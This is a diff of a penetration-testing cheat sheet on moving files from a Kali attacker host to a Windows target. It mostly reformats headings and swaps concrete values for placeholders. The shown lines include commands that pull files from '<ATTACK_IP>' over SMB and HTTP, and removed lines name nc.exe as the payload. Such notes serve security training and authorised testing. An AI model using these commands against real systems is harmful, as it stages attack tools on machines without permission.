@@ -89,35 +89,33 @@ iwr http://<ATTACK_IP> -UseBasicParsing
 
 # 🔄 Windows File Transfer Commands
 
-## 1. Download (Kali to Windows)
+1. Download (Kali to Windows)
+A. SMB (Port 445)
+How to Use: Start the SMB server on Kali inside the folder where your file is saved, then run copy on Windows cmd.exe.
 
-### A. SMB (Port 445)
-* **How to Use:** Start the SMB server on Kali inside the folder where your file is saved, then run `copy` on Windows `cmd.exe`.
+Kali (Start SMB Server):
+~~~bash
+sudo impacket-smbserver share -smb2support <LOCAL_FOLDER_PATH>
+~~~
 
-**Kali (Start SMB Server):**
-```bash
-sudo impacket-smbserver share -smb2support /tmp/smbshare
-```
+Windows (cmd.exe — Copy File):
+~~~cmd
+copy \\<ATTACK_IP>\share\<FILE_NAME>
+~~~
 
-**Windows (`cmd.exe` — Copy File):**
-```cmd
-copy \\<ATTACK_IP>\share\nc.exe
-```
+With Credentials (If Guest Access Blocked):
+How to Use: Start SMB with -user and -password on Kali, mount it as drive n: on Windows, then copy.
 
-**With Credentials (If Guest Access Blocked):**
-* **How to Use:** Start SMB with `-user` and `-password` on Kali, mount it as drive `n:` on Windows, then copy.
+Kali (Start Authenticated SMB Server):
+~~~bash
+sudo impacket-smbserver share -smb2support <LOCAL_FOLDER_PATH> -user test -password test
+~~~
 
-**Kali (Start Authenticated SMB Server):**
-```bash
-sudo impacket-smbserver share -smb2support /tmp/smbshare -user test -password test
-```
-
-**Windows (`cmd.exe` — Mount Drive & Copy):**
-```cmd
+Windows (cmd.exe — Mount Drive & Copy):
+~~~cmd
 net use n: \\<ATTACK_IP>\share /user:test test
-copy n:\nc.exe
-```
-
+copy n:\<FILE_NAME>
+~~~
 ---
 
 ### B. PowerShell Web Download (HTTP/HTTPS)
